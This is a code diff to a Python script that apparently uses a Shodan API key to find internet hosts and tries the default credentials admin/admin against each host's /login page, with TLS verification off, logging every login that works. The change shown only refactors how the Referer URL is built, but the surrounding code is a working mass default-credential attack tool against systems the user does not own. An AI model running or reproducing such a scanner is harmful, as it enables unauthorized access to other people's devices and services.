@@ -17,7 +17,7 @@ import os
 import sys
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-from common import get_api_key, open_output
+from common import get_api_key, http_url, open_output
 
 # Optionally hardcode your Shodan API key here, or leave empty to use $SHODAN_API_KEY
 API_KEY = ""
@@ -33,7 +33,7 @@ def login (IP,PORT,CC):
 		else:
 			http_type = "http"
 		rawBody = "{\"user\":\"admin\",\"email\":\"\",\"password\":\"admin\"}"
-		headers = {"Accept":"application/json, text/plain, */*","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0","Referer":"https://"+IP+":"+PORT+"/login","Connection":"close","Accept-Language":"en-GB,en;q=0.5","Accept-Encoding":"gzip, deflate","Content-Type":"application/json;charset=utf-8"}
+		headers = {"Accept":"application/json, text/plain, */*","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0","Referer":http_url(IP, PORT, scheme="https")+"/login","Connection":"close","Accept-Language":"en-GB,en;q=0.5","Accept-Encoding":"gzip, deflate","Content-Type":"application/json;charset=utf-8"}
 		response = session.post(""+http_type+"://"+IP+":"+PORT+"/login", data=rawBody, headers=headers, verify=False)
 		if response.status_code == 200:
 			print ("[*]Found Working Login ... Logging to file.[*]")
